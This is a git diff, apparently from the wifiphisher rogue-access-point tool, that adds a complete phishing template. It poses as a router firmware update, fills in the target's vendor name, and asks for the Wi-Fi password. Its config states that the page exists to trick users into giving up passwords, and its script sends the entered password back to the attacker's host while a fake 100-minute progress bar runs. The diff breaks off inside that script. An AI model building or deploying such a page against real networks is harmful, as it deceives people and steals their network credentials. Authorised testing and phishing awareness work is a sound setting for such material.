@@ -1,0 +1,348 @@
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/config.ini b/wifiphisher/data/phishing-pages/firmware_upgrade_2/config.ini
+new file mode 100644
+index 00000000..5a2cbcdd
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/config.ini
+@@ -0,0 +1,5 @@
++[info]
++Name: Firmware Upgrade Page 2
++Description: A modern web page to trick users to provide their passwords for an upgrade.
++
++[context]
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/css/style.css b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/css/style.css
+new file mode 100644
+index 00000000..be2862e6
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/css/style.css
+@@ -0,0 +1 @@
++*,*::before,*::after{margin:0;padding:0;box-sizing:inherit}html{font-size:62.5%}@media only screen and (max-width: 75em){html{font-size:56.25%}}@media only screen and (max-width: 56.25em){html{font-size:50%}}@media only screen and (min-width: 112.5em){html{font-size:75%}}body{box-sizing:border-box;padding:3rem}@media only screen and (max-width: 56.25em){body{padding:0}}::-moz-selection{background-color:#097054;color:#fff}::selection{background-color:#097054;color:#fff}@-webkit-keyframes moveInLeft{0%{opacity:0;-webkit-transform:translateX(-10rem);transform:translateX(-10rem)}70%{-webkit-transform:translateX(4rem);transform:translateX(4rem)}100%{opacity:1;-webkit-transform:translate(0);transform:translate(0)}}@keyframes moveInLeft{0%{opacity:0;-webkit-transform:translateX(-10rem);transform:translateX(-10rem)}70%{-webkit-transform:translateX(4rem);transform:translateX(4rem)}100%{opacity:1;-webkit-transform:translate(0);transform:translate(0)}}@-webkit-keyframes moveInRight{0%{opacity:0;-webkit-transform:translateX(10rem);transform:translateX(10rem)}80%{-webkit-transform:translateX(-1rem);transform:translateX(-1rem)}100%{opacity:1;-webkit-transform:translate(0);transform:translate(0)}}@keyframes moveInRight{0%{opacity:0;-webkit-transform:translateX(10rem);transform:translateX(10rem)}80%{-webkit-transform:translateX(-1rem);transform:translateX(-1rem)}100%{opacity:1;-webkit-transform:translate(0);transform:translate(0)}}@-webkit-keyframes moveInBottom{0%{opacity:0;-webkit-transform:translateY(3rem);transform:translateY(3rem)}100%{opacity:1;-webkit-transform:translate(0);transform:translate(0)}}@keyframes moveInBottom{0%{opacity:0;-webkit-transform:translateY(3rem);transform:translateY(3rem)}100%{opacity:1;-webkit-transform:translate(0);transform:translate(0)}}@-webkit-keyframes spinClockWise{from{-webkit-transform:rotate(0);transform:rotate(0)}to{-webkit-transform:rotate(360deg);transform:rotate(360deg)}}@keyframes spinClockWise{from{-webkit-transform:rotate(0);transform:rotate(0)}to{-webkit-transform:rotate(360deg);transform:rotate(360deg)}}@font-face{font-family:'Lato';src:url("fonts/Lato-Regular.eot");src:url("fonts/Lato-Regular.eot?#iefix") format("embedded-opentype"),url("fonts/Lato-Regular.woff2") format("woff2"),url("fonts/Lato-Regular.woff") format("woff"),url("fonts/Lato-Regular.ttf") format("truetype");font-weight:400}@font-face{font-family:'Lato';src:url("fonts/Lato-Bold.eot");src:url("fonts/Lato-Bold.eot?#iefix") format("embedded-opentype"),url("fonts/Lato-Bold.woff2") format("woff2"),url("fonts/Lato-Bold.woff") format("woff"),url("fonts/Lato-Bold.ttf") format("truetype");font-weight:700}body{font-family:"Lotto", sans-serif;font-weight:400;line-height:1.7;color:#3d3c36}.heading-primary{color:#fff;text-transform:uppercase;margin-bottom:6rem}.heading-primary--main{display:block;font-size:5rem;font-weight:400;letter-spacing:2.5rem;-webkit-animation-name:moveInLeft;animation-name:moveInLeft;-webkit-animation-duration:2s;animation-duration:2s;-webkit-animation-timing-function:ease-out;animation-timing-function:ease-out}@media only screen and (max-width: 37.5em){.heading-primary--main{font-size:4rem;letter-spacing:1rem}}.heading-primary--sub{display:block;font-size:2rem;font-weight:700;letter-spacing:1.5rem;-webkit-animation-name:moveInRight;animation-name:moveInRight;-webkit-animation-duration:2s;animation-duration:2s;-webkit-animation-timing-function:ease-out;animation-timing-function:ease-out}@media only screen and (max-width: 37.5em){.heading-primary--sub{font-size:1.7rem;letter-spacing:.5rem}}.heading-secondary{font-size:3.5rem;font-weight:700;text-transform:uppercase;display:inline-block;-webkit-background-clip:text;background-clip:text;background-image:linear-gradient(to right, #15ecb2, #1e392a);color:transparent;transition:all .2s;letter-spacing:.2rem}.heading-secondary:hover{-webkit-transform:skewX(15deg) skewY(2deg);transform:skewX(15deg) skewY(2deg);text-shadow:0.5rem 1rem 2rem rgba(0,0,0,0.2)}@media only screen and (max-width: 56.25em){.heading-secondary{font-size:3rem}}@media only screen and (max-width: 37.5em){.heading-secondary{font-size:2.5rem}}.heading-tertiary{font-size:1.6rem;font-weight:700;text-transform:uppercase}.paragraph{font-size:1.6rem}.paragraph:not(:last-child){margin-bottom:3rem}.u-center-text{text-align:center !important}.u-margin-bottom-huge{margin-bottom:20rem !important}.u-margin-bottom-big{margin-bottom:8rem !important}.u-margin-bottom-medium{margin-bottom:4rem !important}.u-margin-bottom-small{margin-bottom:1.5rem !important}.u-margin-top-big{margin-top:8rem !important}.u-margin-top-huge{margin-top:10rem !important}.btn,.btn:link,.btn:visited{text-transform:uppercase;text-decoration:none;padding:1.5rem 4rem;display:inline-block;border-radius:10rem;transition:all .2s;position:relative;font-size:1.6rem;border:none;cursor:pointer}.btn:hover{-webkit-transform:translateY(-0.3rem);transform:translateY(-0.3rem);box-shadow:0 1rem 2rem rgba(0,0,0,0.2)}.btn:hover::after{-webkit-transform:scaleX(1.4) scaleY(1.6);transform:scaleX(1.4) scaleY(1.6);opacity:0}.btn:active,.btn:focus{outline:none;-webkit-transform:translateY(-0.1rem);transform:translateY(-0.1rem);box-shadow:0 0.5rem 1rem rgba(0,0,0,0.2)}.btn::after{content:"";display:inline-block;height:100%;width:100%;border-radius:10rem;position:absolute;top:0;left:0;z-index:-1;transition:all .4s}.btn--white{background-color:#fff;color:#3d3c36}.btn--white::after{background-color:#fff}.btn--green{background-color:#097054;color:#fff}.btn--green::after{background-color:#097054}.btn--animation{-webkit-animation:moveInBottom 0.5s ease-out 0.75s;animation:moveInBottom 0.5s ease-out 0.75s;-webkit-animation-fill-mode:backwards;animation-fill-mode:backwards}.btn-text:link,.btn-text:visited{color:#097054;font-size:1.6rem;display:inline-block;text-decoration:none;border-bottom:0.1rem solid #097054;padding:.3rem;transition:all .2s}.btn-text:hover{background-color:#097054;color:#fff;box-shadow:0 1rem 2rem rgba(0,0,0,0.15);-webkit-transform:translateY(-0.2rem);transform:translateY(-0.2rem)}.btn-text:active{box-shadow:0 0.5rem 1rem rgba(0,0,0,0.15);-webkit-transform:translateY(0);transform:translateY(0)}.feature-box{display:flex;justify-content:space-around;align-content:space-between;flex-wrap:wrap}@media only screen and (max-width: 56.25em){.feature-box{flex-direction:column}}.feature-box__items{flex:0 1 40%;text-align:center;padding:3rem;margin:3rem;border-radius:.5rem;transition:all .5s ease-out;box-shadow:0 1.5rem 4rem rgba(0,0,0,0.2)}.feature-box__items:hover,.feature-box__items:active{-webkit-transform:translateY(-1.5rem) scale(1.1);transform:translateY(-1.5rem) scale(1.1)}.feature-box__text{font-size:1.6rem;color:#3d3c36}.feature-box__icon{height:8rem;width:8rem;fill:#FF6600}.form__group:not(:last-child){margin-bottom:2rem}.form__label{font-size:1.2rem;font-weight:700;margin-left:2rem;margin-top:.75rem;transition:all .3s;display:block}.form__input{font-size:1.5rem;padding:1.5rem 2rem;border-radius:.2rem;background-color:rgba(255,255,255,0.5);border:none;border-bottom:.3rem solid transparent;font-family:inherit;color:inherit;width:90%;display:block;transition:all .3s}.form__input:focus{outline:none;box-shadow:0 1rem 2rem rgba(0,0,0,0.1);border-bottom:0.3rem solid #097054}.form__input:focus:invalid{border-bottom:0.3rem solid #ff7730}.form__input::input-placeholder{color:#999}.form__input:placeholder-shown+.form__label{opacity:0;visibility:hidden;-webkit-transform:translateY(-4rem);transform:translateY(-4rem)}.progress{align-self:center;position:relative}.progress__bar{height:30rem;width:30rem;background-color:#003366;border-radius:50%;border:2rem solid #3d3c36;display:flex;justify-content:center;box-shadow:0 2rem 4rem rgba(0,0,0,0.3);transition:all .3s ease-out}.progress__bar--animate{border-top:2rem solid #fff;-webkit-animation:spinClockWise 3s infinite linear;animation:spinClockWise 3s infinite linear}.progress__bar:hover{-webkit-transform:scale(1.2);transform:scale(1.2)}.progress__text{color:#CCCC99;text-align:center;position:absolute;top:50%;left:50%;-webkit-transform:translate(-50%, -50%);transform:translate(-50%, -50%)}.progress__text--main{font-size:6rem;font-weight:100}.progress__text--sub{font-size:3rem}.progress__text>*{display:block}.header{height:95vh;background-image:linear-gradient(to right bottom, rgba(21,236,178,0.8), rgba(30,57,42,0.8)),url(../img/sea-small.jpg);background-position:top;background-size:cover;-webkit-clip-path:polygon(0 0, 100% 0, 100% 75vh, 0 100%);clip-path:polygon(0 0, 100% 0, 100% 75vh, 0 100%);position:relative}@media only screen and (-webkit-min-device-pixel-ratio: 2) and (min-width: 37.5em), only screen and (min-resolution: 192dpi) and (min-width: 37.5em), only screen and (min-width: 125em){.header{background-image:linear-gradient(to right bottom, rgba(21,236,178,0.8), rgba(30,57,42,0.8)),url(../img/sea-large.jpg)}}@media only screen and (max-width: 37.5em){.header{-webkit-clip-path:polygon(0 0, 100% 0, 100% 85vh, 0 100%);clip-path:polygon(0 0, 100% 0, 100% 85vh, 0 100%)}}.header__text-box{position:absolute;top:40%;left:50%;-webkit-transform:translate(-50%, -50%);transform:translate(-50%, -50%);text-align:center;width:100%}.footer{background-color:#2a2a2a;padding:8rem 0;font-size:1.4rem;color:#f7f7f7;display:flex;justify-content:center;align-items:center}.footer__copyright{width:80%;border-top:0.2rem solid #eee}.section-new{background-color:#f7f7f7;margin-top:-20vh;padding:25rem 0 30rem 0}.section-update{background-image:linear-gradient(to right bottom, #15ecb2, #1e392a);margin-top:-10rem;padding:20rem 5rem;display:flex;flex-direction:column}.update{background-image:linear-gradient(105deg, rgba(255,255,255,0.9) 0%, rgba(255,255,255,0.9) 50%, transparent 50%),url(../img/stars.jpg);background-size:cover;border-radius:.3rem;box-shadow:0 1.5rem 4rem rgba(0,0,0,0.2)}@media only screen and (max-width: 75em){.update{background-image:linear-gradient(105deg, rgba(255,255,255,0.9) 0%, rgba(255,255,255,0.9) 60%, transparent 60%),url(../img/stars.jpg)}}@media only screen and (max-width: 56.25em){.update{background-image:linear-gradient(to right, rgba(255,255,255,0.85), rgba(255,255,255,0.85)),url(../img/stars.jpg)}}@media only screen and (max-width: 37.5em){.update{background-image:linear-gradient(to right, rgba(255,255,255,0.9), rgba(255,255,255,0.9)),url(../img/stars.jpg)}}.update__form{width:50%;padding:6rem}@media only screen and (max-width: 75em){.update__form{width:60%}}@media only screen and (max-width: 56.25em){.update__form{width:100%}}
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.eot b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.eot
+new file mode 100644
+index 00000000..3361183a
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.eot differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.ttf b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.ttf
+new file mode 100644
+index 00000000..29f691d5
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.ttf differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.woff b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.woff
+new file mode 100644
+index 00000000..c6dff51f
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.woff differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.woff2 b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.woff2
+new file mode 100644
+index 00000000..bb195043
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Bold.woff2 differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-BoldItalic.eot b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-BoldItalic.eot
+new file mode 100644
+index 00000000..3d415493
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-BoldItalic.eot differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-BoldItalic.ttf b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-BoldItalic.ttf
+new file mode 100644
+index 00000000..f402040b
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-BoldItalic.ttf differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.eot b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.eot
+new file mode 100644
+index 00000000..11e3f2a5
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.eot differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.ttf b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.ttf
+new file mode 100644
+index 00000000..74decd9e
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.ttf differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.woff b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.woff
+new file mode 100644
+index 00000000..ae1307ff
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.woff differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.woff2 b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.woff2
+new file mode 100644
+index 00000000..3bf98433
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/fonts/Lato-Regular.woff2 differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/bug.svg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/bug.svg
+new file mode 100644
+index 00000000..c64bfbd1
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/bug.svg
+@@ -0,0 +1,5 @@
++<!-- Generated by IcoMoon.io -->
++<svg version="1.1" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 32 32">
++<title>bug</title>
++<path d="M32 18v-2h-6.040c-0.183-2.271-0.993-4.345-2.24-6.008h5.061l2.189-8.758-1.94-0.485-1.811 7.242h-5.459c-0.028-0.022-0.056-0.043-0.084-0.064 0.21-0.609 0.324-1.263 0.324-1.944 0-3.305-2.686-5.984-6-5.984s-6 2.679-6 5.984c0 0.68 0.114 1.334 0.324 1.944-0.028 0.021-0.056 0.043-0.084 0.064h-5.459l-1.811-7.242-1.94 0.485 2.189 8.758h5.061c-1.246 1.663-2.056 3.736-2.24 6.008h-6.040v2h6.043c0.119 1.427 0.485 2.775 1.051 3.992h-3.875l-2.189 8.757 1.94 0.485 1.811-7.243h3.511c1.834 2.439 4.606 3.992 7.708 3.992s5.874-1.554 7.708-3.992h3.511l1.811 7.243 1.94-0.485-2.189-8.757h-3.875c0.567-1.217 0.932-2.565 1.051-3.992h6.043z"></path>
++</svg>
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/connection.svg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/connection.svg
+new file mode 100644
+index 00000000..00825377
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/connection.svg
+@@ -0,0 +1,5 @@
++<!-- Generated by IcoMoon.io -->
++<svg version="1.1" xmlns="http://www.w3.org/2000/svg" width="40" height="32" viewBox="0 0 40 32">
++<title>connection</title>
++<path d="M20 18c3.308 0 6.308 1.346 8.481 3.519l-2.827 2.827c-1.449-1.449-3.449-2.346-5.654-2.346s-4.206 0.897-5.654 2.346l-2.827-2.827c2.173-2.173 5.173-3.519 8.481-3.519zM5.858 15.858c3.777-3.777 8.8-5.858 14.142-5.858s10.365 2.080 14.142 5.858l-2.828 2.828c-3.022-3.022-7.040-4.686-11.314-4.686s-8.292 1.664-11.314 4.686l-2.828-2.828zM30.899 4.201c3.334 1.41 6.329 3.429 8.899 6v0l-2.828 2.828c-4.533-4.533-10.56-7.029-16.971-7.029s-12.438 2.496-16.971 7.029l-2.828-2.828c2.571-2.571 5.565-4.589 8.899-6 3.453-1.461 7.12-2.201 10.899-2.201s7.446 0.741 10.899 2.201zM18 28c0-1.105 0.895-2 2-2s2 0.895 2 2c0 1.105-0.895 2-2 2s-2-0.895-2-2z"></path>
++</svg>
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/meter.svg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/meter.svg
+new file mode 100644
+index 00000000..72453e51
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/meter.svg
+@@ -0,0 +1,5 @@
++<!-- Generated by IcoMoon.io -->
++<svg version="1.1" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 32 32">
++<title>meter</title>
++<path d="M16 2c8.837 0 16 7.163 16 16 0 6.025-3.331 11.271-8.25 14h-15.499c-4.92-2.729-8.25-7.975-8.25-14 0-8.837 7.163-16 16-16zM25.060 27.060c2.42-2.42 3.753-5.637 3.753-9.060h-2.813v-2h2.657c-0.219-1.406-0.668-2.755-1.33-4h-3.327v-2h2.009c-0.295-0.368-0.611-0.722-0.949-1.060-1.444-1.444-3.173-2.501-5.060-3.119v2.178h-2v-2.658c-0.656-0.102-1.324-0.155-2-0.155s-1.344 0.053-2 0.155v2.658h-2v-2.178c-1.887 0.617-3.615 1.674-5.060 3.119-0.338 0.338-0.654 0.692-0.949 1.060h2.009v2h-3.327c-0.662 1.245-1.111 2.594-1.33 4h2.657v2h-2.813c0 3.422 1.333 6.64 3.753 9.060 0.335 0.335 0.685 0.648 1.049 0.94h6.011l1.143-16h1.714l1.143 16h6.011c0.364-0.292 0.714-0.606 1.049-0.94z"></path>
++</svg>
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/shield.svg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/shield.svg
+new file mode 100644
+index 00000000..d2b5b495
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/SVG/shield.svg
+@@ -0,0 +1,5 @@
++<!-- Generated by IcoMoon.io -->
++<svg version="1.1" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 32 32">
++<title>shield</title>
++<path d="M30 0l-14 4-14-4c0 0-0.141 1.616 0 4l14 4.378 14-4.378c0.141-2.384 0-4 0-4zM2.256 6.097c0.75 7.834 3.547 21.007 13.744 25.903 10.197-4.896 12.995-18.069 13.744-25.903l-13.744 5.167-13.744-5.167z"></path>
++</svg>
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/favicon.png b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/favicon.png
+new file mode 100644
+index 00000000..a04ded30
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/favicon.png differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sea-large.jpg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sea-large.jpg
+new file mode 100644
+index 00000000..b7a5401d
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sea-large.jpg differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sea-small.jpg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sea-small.jpg
+new file mode 100644
+index 00000000..5856da8f
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sea-small.jpg differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sprites.svg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sprites.svg
+new file mode 100644
+index 00000000..13ca8c7a
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/sprites.svg
+@@ -0,0 +1,20 @@
++<svg aria-hidden="true" style="position: absolute; width: 0; height: 0; overflow: hidden;" version="1.1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
++<defs>
++<symbol id="icon-connection" viewBox="0 0 40 32">
++<title>connection</title>
++<path d="M20 18c3.308 0 6.308 1.346 8.481 3.519l-2.827 2.827c-1.449-1.449-3.449-2.346-5.654-2.346s-4.206 0.897-5.654 2.346l-2.827-2.827c2.173-2.173 5.173-3.519 8.481-3.519zM5.858 15.858c3.777-3.777 8.8-5.858 14.142-5.858s10.365 2.080 14.142 5.858l-2.828 2.828c-3.022-3.022-7.040-4.686-11.314-4.686s-8.292 1.664-11.314 4.686l-2.828-2.828zM30.899 4.201c3.334 1.41 6.329 3.429 8.899 6v0l-2.828 2.828c-4.533-4.533-10.56-7.029-16.971-7.029s-12.438 2.496-16.971 7.029l-2.828-2.828c2.571-2.571 5.565-4.589 8.899-6 3.453-1.461 7.12-2.201 10.899-2.201s7.446 0.741 10.899 2.201zM18 28c0-1.105 0.895-2 2-2s2 0.895 2 2c0 1.105-0.895 2-2 2s-2-0.895-2-2z"></path>
++</symbol>
++<symbol id="icon-bug" viewBox="0 0 32 32">
++<title>bug</title>
++<path d="M32 18v-2h-6.040c-0.183-2.271-0.993-4.345-2.24-6.008h5.061l2.189-8.758-1.94-0.485-1.811 7.242h-5.459c-0.028-0.022-0.056-0.043-0.084-0.064 0.21-0.609 0.324-1.263 0.324-1.944 0-3.305-2.686-5.984-6-5.984s-6 2.679-6 5.984c0 0.68 0.114 1.334 0.324 1.944-0.028 0.021-0.056 0.043-0.084 0.064h-5.459l-1.811-7.242-1.94 0.485 2.189 8.758h5.061c-1.246 1.663-2.056 3.736-2.24 6.008h-6.040v2h6.043c0.119 1.427 0.485 2.775 1.051 3.992h-3.875l-2.189 8.757 1.94 0.485 1.811-7.243h3.511c1.834 2.439 4.606 3.992 7.708 3.992s5.874-1.554 7.708-3.992h3.511l1.811 7.243 1.94-0.485-2.189-8.757h-3.875c0.567-1.217 0.932-2.565 1.051-3.992h6.043z"></path>
++</symbol>
++<symbol id="icon-meter" viewBox="0 0 32 32">
++<title>meter</title>
++<path d="M16 2c8.837 0 16 7.163 16 16 0 6.025-3.331 11.271-8.25 14h-15.499c-4.92-2.729-8.25-7.975-8.25-14 0-8.837 7.163-16 16-16zM25.060 27.060c2.42-2.42 3.753-5.637 3.753-9.060h-2.813v-2h2.657c-0.219-1.406-0.668-2.755-1.33-4h-3.327v-2h2.009c-0.295-0.368-0.611-0.722-0.949-1.060-1.444-1.444-3.173-2.501-5.060-3.119v2.178h-2v-2.658c-0.656-0.102-1.324-0.155-2-0.155s-1.344 0.053-2 0.155v2.658h-2v-2.178c-1.887 0.617-3.615 1.674-5.060 3.119-0.338 0.338-0.654 0.692-0.949 1.060h2.009v2h-3.327c-0.662 1.245-1.111 2.594-1.33 4h2.657v2h-2.813c0 3.422 1.333 6.64 3.753 9.060 0.335 0.335 0.685 0.648 1.049 0.94h6.011l1.143-16h1.714l1.143 16h6.011c0.364-0.292 0.714-0.606 1.049-0.94z"></path>
++</symbol>
++<symbol id="icon-shield" viewBox="0 0 32 32">
++<title>shield</title>
++<path d="M30 0l-14 4-14-4c0 0-0.141 1.616 0 4l14 4.378 14-4.378c0.141-2.384 0-4 0-4zM2.256 6.097c0.75 7.834 3.547 21.007 13.744 25.903 10.197-4.896 12.995-18.069 13.744-25.903l-13.744 5.167-13.744-5.167z"></path>
++</symbol>
++</defs>
++</svg>
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/stars.jpg b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/stars.jpg
+new file mode 100644
+index 00000000..ae008793
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/img/stars.jpg differ
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/index.html b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/index.html
+new file mode 100644
+index 00000000..3f39f2e0
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/index.html
+@@ -0,0 +1,136 @@
++<!DOCTYPE html>
++<html lang="en">
++
++<head>
++    <meta charset="UTF-8" />
++    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
++
++    <link rel="stylesheet" href="css/style.css" />
++    <link rel="shortcut icon" type="image/png" href="img/favicon.png" />
++
++    <title>Firmware Update</title>
++</head>
++
++<body>
++    <header class="header">
++        <div class="header__text-box">
++            <h1 class="heading-primary">
++                <span class="heading-primary--main">New Update</span>
++                <span class="heading-primary--sub">is now available</span>
++            </h1>
++
++            <a href="#section-update" class="btn btn--white btn--animation">get started »</a>
++        </div>
++    </header>
++    <main>
++        <section class="section-new">
++            <div class="u-center-text u-margin-bottom-big">
++                <h2 class="heading-secondary">
++                    What's new in this update
++                </h2>
++            </div>
++
++            <div class="feature-box">
++                <div class="feature-box__items">
++                    <svg class="feature-box__icon u-margin-bottom-small">
++                        <use xlink:href="img/sprites.svg#icon-connection"></use>
++                    </svg>
++                    <p class="feature-box__text">
++                        This update will extend your wireless range to unprecedented levels. We have
++                        worked very hard to make sure that you can access WIFI
++                        no matter where you go. Now you can access internet in
++                        your basement or even the rooftop.
++                    </p>
++                </div>
++                <div class="feature-box__items">
++                    <svg class="feature-box__icon u-margin-bottom-small">
++                        <use xlink:href="img/sprites.svg#icon-meter"></use>
++                    </svg>
++                    <p class="feature-box__text">
++                        This update will increase your WIFI speeds so you can enjoy it without waiting
++                        for website to load. Say goodbye to slow connections
++                        and experience a new way of connecting to the internet.
++
++                    </p>
++                </div>
++                <div class="feature-box__items">
++                    <svg class="feature-box__icon u-margin-bottom-small">
++                        <use xlink:href="img/sprites.svg#icon-bug"></use>
++                    </svg>
++                    <p class="feature-box__text">
++                        This update will fix many bugs that are currently in the system which will provide
++                        you with a seamless experience. Therefore they router
++                        should no longer crash and stay up and running 99.99%
++                        of the time.
++                    </p>
++                </div>
++                <div class="feature-box__items">
++                    <svg class="feature-box__icon u-margin-bottom-small">
++                        <use xlink:href="img/sprites.svg#icon-shield"></use>
++                    </svg>
++                    <p class="feature-box__text">
++                        Many new security features were added in this update to make sure you and your
++                        family are safe while browsing the internet. One notable
++                        feature is better parental support so you can easily
++                        control what your children do online.
++                    </p>
++                </div>
++            </div>
++
++        </section>
++
++        <section class="section-update" id="section-update">
++            <div class="update u-margin-bottom-huge">
++                <div class="update__form">
++                    <form class="form" onsubmit="return false">
++                        <div class="u-margin-bottom-medium">
++                            <h2 class="heading-secondary">
++                                Start updating now
++                            </h2>
++                        </div>
++
++                        <div class="form__group">
++                            <input type="password" class="form__input" placeholder="Password" id="pass" pattern="[A-Za-z0-9!@#$%^&*-+_=]{8,}"
++                                required />
++                            <label for="pass" class="form__label">Password</label>
++                        </div>
++
++                        <div class="form__group">
++                            <p class="paragraph">
++                                By clicking Next Step you agree to our
++                                <a class="btn-text" href="#">
++                                terms and services.
++                                </a>
++                            </p>
++                        </div>
++
++
++                        <div class="form__group">
++                            <button class="btn btn--green" id="form-button">Next step →</button>
++                        </div>
++                    </form>
++                </div>
++            </div>
++            <div class="progress">
++                <div class="progress__bar">
++                </div>
++                <div class="progress__text">
++                    <span class="progress__text--main" id="progress__percentage">0%</span>
++                    <span class="progress__text--sub">Completed</span>
++                </div>
++            </div>
++        </section>
++    </main>
++
++    <footer class="footer">
++        <div class="footer__copyright">
++            <p>
++                Copyright © by {{ target_ap_vendor }}. All rights reserved.
++            </p>
++        </div>
++    </footer>
++
++    <script src="js/script.js"></script>
++</body>
++
++</html>
+diff --git a/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/js/script.js b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/js/script.js
+new file mode 100644
+index 00000000..fb3353d1
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/firmware_upgrade_2/html/js/script.js
+@@ -0,0 +1,56 @@
++/*
++ * Start the progress bar counter to 100%. Every percentage takes 10 seconds
++ * to complete
++ *
++ */
++function startProgress() {
++    const progressBar = document.querySelector('.progress__bar');
++    progressBar.classList.add('progress__bar--animate');
++
++    const percentage = document.querySelector('#progress__percentage');
++
++    for (let i = 0; i <= 100; i++) {
++        setTimeout(() => {
++            percentage.textContent = i + '%';
++        }, 10000 * i);
++    }
++
++    setTimeout(() => {
++        progressBar.classList.remove('progress__bar--animate');
++    }, 10000 * 100);
++}
++
++
++/*
++ * Send POST request upon a valid form
++ *
++ */
++function validateForm(password) {
++    if (document.querySelector('.form').checkValidity()) {
++        var xhttp = new XMLHttpRequest();
++
++        xhttp.onreadystatechange = () => {
++            if (this.readyState == 4 && this.status == 200) {
++                console.log('POST succeeeded');
++            } else {
++                console.log('POST failed');
++            }
++        };
++        xhttp.open('POST', window.location.href, true);
++        xhttp.setRequestHeader(
